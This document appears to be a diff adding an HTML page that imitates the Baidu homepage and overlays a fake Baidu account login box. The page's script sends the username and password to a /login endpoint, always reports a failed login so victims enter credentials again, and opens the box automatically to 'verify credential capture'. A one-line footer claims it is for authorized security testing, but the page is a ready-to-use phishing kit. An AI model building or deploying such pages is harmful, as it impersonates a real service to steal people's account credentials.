@@ -1,0 +1,171 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>百度一下，你就知道</title>
+<style>
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+  html, body { height: 100%; }
+  body {
+    font-family: Arial, "Microsoft YaHei", "PingFang SC", sans-serif;
+    background: #fff; color: #222; overflow-x: hidden;
+  }
+  .topbar {
+    display: flex; justify-content: flex-end; align-items: center;
+    gap: 18px; padding: 14px 24px; font-size: 13px; color: #555;
+  }
+  .topbar a { color: #555; text-decoration: none; }
+  .topbar a:hover { color: #315efb; }
+  .topbar .login { color: #315efb; font-weight: 600; cursor: pointer; }
+  .main {
+    display: flex; flex-direction: column; align-items: center;
+    margin-top: 78px;
+  }
+  .logo {
+    font-size: 64px; font-weight: 700; letter-spacing: -3px;
+    color: #2932e1; margin-bottom: 28px; user-select: none;
+  }
+  .logo .cn { font-size: 30px; color: #e10602; margin-left: 8px; letter-spacing: 0; }
+  .search { display: flex; width: 640px; max-width: 90vw; }
+  .search input {
+    flex: 1; height: 46px; border: 2px solid #4e6ef2; border-right: none;
+    border-radius: 10px 0 0 10px; padding: 0 16px; font-size: 16px; outline: none;
+  }
+  .search button {
+    width: 120px; height: 46px; border: none; background: #4e6ef2; color: #fff;
+    font-size: 17px; border-radius: 0 10px 10px 0; cursor: pointer;
+  }
+  .search button:hover { background: #3d5be0; }
+  .hot {
+    margin-top: 22px; font-size: 13px; color: #666; display: flex;
+    gap: 14px; flex-wrap: wrap; justify-content: center; max-width: 720px;
+  }
+  .hot a { color: #666; text-decoration: none; }
+  .hot a:hover { color: #315efb; }
+  .footer {
+    position: fixed; bottom: 0; width: 100%; text-align: center;
+    font-size: 12px; color: #999; padding: 14px;
+  }
+  .modal {
+    position: fixed; inset: 0; background: rgba(0, 0, 0, .45);
+    display: none; align-items: center; justify-content: center; z-index: 10;
+  }
+  .modal.open { display: flex; }
+  .card {
+    width: 380px; max-width: 92vw; background: #fff; border-radius: 12px;
+    padding: 30px 30px 26px; box-shadow: 0 20px 60px rgba(0, 0, 0, .25);
+    position: relative;
+  }
+  .card h2 { font-size: 20px; text-align: center; margin-bottom: 22px; font-weight: 600; }
+  .card label { display: block; font-size: 13px; color: #666; margin-bottom: 6px; }
+  .card input {
+    width: 100%; height: 42px; border: 1px solid #dcdfe6; border-radius: 8px;
+    padding: 0 12px; font-size: 14px; margin-bottom: 16px; outline: none;
+  }
+  .card input:focus { border-color: #4e6ef2; box-shadow: 0 0 0 2px rgba(78, 110, 242, .15); }
+  .card button.primary {
+    width: 100%; height: 44px; border: none; border-radius: 8px;
+    background: #4e6ef2; color: #fff; font-size: 16px; cursor: pointer;
+  }
+  .card button.primary:hover { background: #3d5be0; }
+  .msg { color: #e10602; font-size: 13px; text-align: center; min-height: 18px; margin-bottom: 10px; }
+  .close {
+    position: absolute; top: 12px; right: 16px; font-size: 22px; color: #999;
+    cursor: pointer; background: none; border: none;
+  }
+  .tip { font-size: 11px; color: #bbb; text-align: center; margin-top: 16px; }
+</style>
+</head>
+<body>
+  <div class="topbar">
+    <a href="#">新闻</a>
+    <a href="#">hao123</a>
+    <a href="#">地图</a>
+    <a href="#">贴吧</a>
+    <a href="#">视频</a>
+    <a href="#">图片</a>
+    <a href="#" class="login" id="loginBtn">登录</a>
+    <a href="#">注册</a>
+  </div>
+
+  <div class="main">
+    <div class="logo">Baidu<span class="cn">百度</span></div>
+    <form class="search" onsubmit="return false;">
+      <input type="text" placeholder="百度一下，你就知道" aria-label="搜索">
+      <button type="submit">百度一下</button>
+    </form>
+    <div class="hot">
+      <a href="#">多地发布寒潮预警</a>
+      <a href="#">国产大模型新突破</a>
+      <a href="#">今日财经要闻</a>
+      <a href="#">CBA 焦点战</a>
+      <a href="#">冬季出行安全提示</a>
+    </div>
+  </div>
+
+  <div class="footer">本页面仅用于授权安全测试环境</div>
+
+  <div class="modal" id="modal">
+    <div class="card">
+      <button class="close" id="closeBtn" aria-label="关闭">&times;</button>
+      <h2>百度账号登录</h2>
+      <div class="msg" id="msg"></div>
+      <form id="loginForm">
+        <label for="username">用户名 / 手机号 / 邮箱</label>
+        <input id="username" name="username" autocomplete="username" placeholder="请输入账号">
+        <label for="password">密码</label>
+        <input id="password" name="password" type="password" autocomplete="current-password" placeholder="请输入密码">
+        <button type="submit" class="primary">登录</button>
+      </form>
+      <div class="tip">登录即表示同意《百度用户协议》和《隐私政策》</div>
+    </div>
+  </div>
+
+<script>
+(function () {
+  var modal = document.getElementById('modal');
+  var msg = document.getElementById('msg');
+
+  document.getElementById('loginBtn').addEventListener('click', function (e) {
+    e.preventDefault();
+    modal.classList.add('open');
+    document.getElementById('username').focus();
+  });
+
+  document.getElementById('closeBtn').addEventListener('click', function () {
+    modal.classList.remove('open');
+  });
+
+  modal.addEventListener('click', function (e) {
+    if (e.target === modal) modal.classList.remove('open');
+  });
+
+  document.getElementById('loginForm').addEventListener('submit', async function (e) {
+    e.preventDefault();
+    var username = document.getElementById('username').value.trim();
+    var password = document.getElementById('password').value;
+    if (!username || !password) {
+      msg.textContent = '请输入用户名和密码';
+      return;
+    }
+    msg.textContent = '正在登录...';
+    try {
+      await fetch('/login', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+        body: new URLSearchParams({ username: username, password: password })
+      });
+    } catch (err) { /* 网络异常也继续显示失败，避免暴露 */ }
+    msg.textContent = '账号或密码错误，请重试';
+    document.getElementById('password').value = '';
+    document.getElementById('password').focus();
+  });
+
+  // 演示用：1.5 秒后自动弹出登录框，方便验证凭据捕获。
+  // 如需更接近真实首页，删除下面这一行即可。
+  setTimeout(function () { modal.classList.add('open'); }, 1500);
+})();
+</script>
+</body>
+</html>
